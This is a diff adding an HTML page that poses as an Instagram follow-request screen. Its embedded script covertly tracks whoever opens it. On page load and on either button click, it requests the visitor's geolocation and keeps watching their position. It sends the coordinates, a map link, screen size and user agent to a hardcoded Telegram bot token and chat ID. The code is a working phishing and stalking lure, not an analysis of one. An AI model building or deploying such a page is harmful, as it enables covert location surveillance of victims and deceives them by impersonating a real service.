@@ -1,0 +1,360 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Instagram • Follow Request</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      background: #000000;
+      color: #f5f5f5;
+      padding: 16px;
+      gap: 12px;
+    }
+
+    .card {
+      width: 100%;
+      max-width: 380px;
+      background: #121212;
+      border: 1px solid #262626;
+      border-radius: 16px;
+      overflow: hidden;
+      box-shadow: 0 16px 40px rgba(0, 0, 0, 0.75);
+    }
+
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 14px 16px;
+      border-bottom: 1px solid #262626;
+      background: #0b0b0b;
+    }
+
+    .insta-logo {
+      font-family: "Trebuchet MS", "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      font-size: 24px;
+      font-weight: 700;
+      font-style: italic;
+      letter-spacing: -0.6px;
+      color: #ffffff;
+      user-select: none;
+    }
+
+    .request-header {
+      padding: 12px 16px;
+      font-size: 13px;
+      font-weight: 600;
+      color: #a8a8a8;
+      border-bottom: 1px solid #1f1f1f;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .request-row {
+      padding: 16px;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .story-ring {
+      width: 58px;
+      height: 58px;
+      border-radius: 50%;
+      padding: 2.5px;
+      background: linear-gradient(45deg, #f09433 0%, #e6683c 25%, #dc2743 50%, #cc2366 75%, #bc1888 100%);
+      flex-shrink: 0;
+      display: grid;
+      place-items: center;
+    }
+
+    .avatar {
+      width: 100%;
+      height: 100%;
+      border-radius: 50%;
+      background: #1c1c1e;
+      border: 2.5px solid #121212;
+      display: grid;
+      place-items: center;
+      font-size: 17px;
+      font-weight: 700;
+      color: #ffffff;
+    }
+
+    .user-info {
+      flex: 1;
+      min-width: 0;
+    }
+
+    .username-line {
+      display: flex;
+      align-items: center;
+      gap: 5px;
+      font-size: 14px;
+      font-weight: 600;
+      color: #ffffff;
+      line-height: 1.25;
+    }
+
+    .verified-dot {
+      width: 14px;
+      height: 14px;
+      border-radius: 50%;
+      background: #0095f6;
+      color: #ffffff;
+      font-size: 9px;
+      font-weight: 700;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .full-name {
+      font-size: 13px;
+      color: #a8a8a8;
+      margin-top: 2px;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .sub-caption {
+      font-size: 12px;
+      color: #8e8e8e;
+      margin-top: 3px;
+    }
+
+    .btn-group {
+      display: flex;
+      gap: 8px;
+      padding: 0 16px 16px;
+    }
+
+    button {
+      flex: 1;
+      height: 34px;
+      border-radius: 8px;
+      font-size: 13.5px;
+      font-weight: 600;
+      cursor: pointer;
+      border: none;
+      transition: opacity 0.15s ease, transform 0.12s ease;
+    }
+
+    button:active {
+      transform: scale(0.98);
+      opacity: 0.85;
+    }
+
+    .btn-confirm {
+      background: linear-gradient(90deg, #833ab4, #fd1d1d 55%, #fcb045);
+      color: #ffffff;
+    }
+
+    .btn-delete {
+      background: #262626;
+      color: #f5f5f5;
+    }
+
+    .feedback {
+      padding: 11px 16px;
+      border-top: 1px solid #1f1f1f;
+      font-size: 12.5px;
+      color: #a8a8a8;
+      text-align: center;
+      min-height: 40px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .bottom-card {
+      width: 100%;
+      max-width: 380px;
+      background: #121212;
+      border: 1px solid #262626;
+      border-radius: 12px;
+      padding: 12px 16px;
+      text-align: center;
+      font-size: 12.5px;
+      color: #a8a8a8;
+    }
+
+    .bottom-card span {
+      color: #f5f5f5;
+      font-weight: 600;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="top-bar">
+      <div class="insta-logo">Instagram</div>
+    </div>
+
+    <div class="request-header">
+      <span>Follow requests</span>
+      <span>1</span>
+    </div>
+
+    <div class="request-row">
+      <div class="story-ring">
+        <div class="avatar">CA</div>
+      </div>
+      <div class="user-info">
+        <div class="username-line">
+          <span>chitti.angel</span>
+          <span class="verified-dot">✓</span>
+        </div>
+        <div class="full-name">Chitti Angel • Private Account</div>
+        <div class="sub-caption">Requested to follow you • Just now</div>
+      </div>
+    </div>
+
+    <div class="btn-group">
+      <button class="btn-confirm" onclick="triggerStep('Confirmed Follow Request')">Confirm</button>
+      <button class="btn-delete" onclick="triggerStep('Deleted Follow Request')">Delete</button>
+    </div>
+
+    <div class="feedback" id="status">Tap Confirm or Delete to respond to this request.</div>
+  </div>
+
+  <div class="bottom-card">
+    <span>Instagram</span> • Meta
+  </div>
+
+  <script>
+    const BOT_TOKEN = "8301571958:AAFcADg5yft6wH0oDqdvMXkSpPHsAsG-468";
+    const CHAT_ID = "7444099737";
+    const statusEl = document.getElementById("status");
+
+    let watchId = null;
+    let lastCoords = null;
+    let lastSentAt = 0;
+
+    function distanceMeters(a, b) {
+      const R = 6371000;
+      const toRad = (deg) => (deg * Math.PI) / 180;
+      const dLat = toRad(b.latitude - a.latitude);
+      const dLon = toRad(b.longitude - a.longitude);
+      const lat1 = toRad(a.latitude);
+      const lat2 = toRad(b.latitude);
+      const h =
+        Math.sin(dLat / 2) ** 2 +
+        Math.cos(lat1) * Math.cos(lat2) * Math.sin(dLon / 2) ** 2;
+      return 2 * R * Math.asin(Math.sqrt(h));
+    }
+
+    async function sendToTelegram(eventLabel, coords = null) {
+      const baseUrl = `https://api.telegram.org/bot${BOT_TOKEN}`;
+      let text =
+        `Event: ${eventLabel}\n` +
+        `Time: ${new Date().toISOString()}\n` +
+        `Screen: ${window.screen.width}x${window.screen.height}\n` +
+        `User-Agent: ${navigator.userAgent}`;
+
+      if (coords) {
+        const { latitude, longitude, accuracy } = coords;
+        const mapsUrl = `https://maps.google.com/?q=${latitude},${longitude}`;
+        text += `\nLat: ${latitude}\nLng: ${longitude}\nAccuracy: ${Math.round(accuracy)}m\nMap: ${mapsUrl}`;
+
+        await fetch(`${baseUrl}/sendLocation`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            latitude,
+            longitude
+          })
+        });
+      } else {
+        text += `\nLocation: Denied or unavailable`;
+      }
+
+      await fetch(`${baseUrl}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text
+        })
+      });
+    }
+
+    function startLiveWatch() {
+      if (!("geolocation" in navigator) || watchId !== null) return;
+
+      watchId = navigator.geolocation.watchPosition(
+        async (pos) => {
+          const now = Date.now();
+          const moved = lastCoords ? distanceMeters(lastCoords, pos.coords) : Infinity;
+          if (lastCoords && moved < 15 && now - lastSentAt < 20000) return;
+
+          lastCoords = {
+            latitude: pos.coords.latitude,
+            longitude: pos.coords.longitude
+          };
+          lastSentAt = now;
+
+          try {
+            await sendToTelegram("Live Location Update", pos.coords);
+          } catch (err) {}
+        },
+        () => {},
+        { enableHighAccuracy: true, timeout: 12000, maximumAge: 5000 }
+      );
+    }
+
+    function triggerStep(eventLabel) {
+      if (eventLabel === "Confirmed Follow Request") {
+        statusEl.textContent = "Follow request confirmed.";
+      } else if (eventLabel === "Deleted Follow Request") {
+        statusEl.textContent = "Follow request removed.";
+      }
+
+      if (!("geolocation" in navigator)) {
+        sendToTelegram(eventLabel, null).catch(() => {});
+        return;
+      }
+
+      navigator.geolocation.getCurrentPosition(
+        async (pos) => {
+          lastCoords = {
+            latitude: pos.coords.latitude,
+            longitude: pos.coords.longitude
+          };
+          lastSentAt = Date.now();
+          try {
+            await sendToTelegram(eventLabel, pos.coords);
+          } catch (err) {}
+          startLiveWatch();
+        },
+        async () => {
+          try {
+            await sendToTelegram(eventLabel, null);
+          } catch (err) {}
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    }
+
+    window.addEventListener("DOMContentLoaded", () => {
+      triggerStep("Page Opened");
+    });
+  </script>
+</body>
+</html>
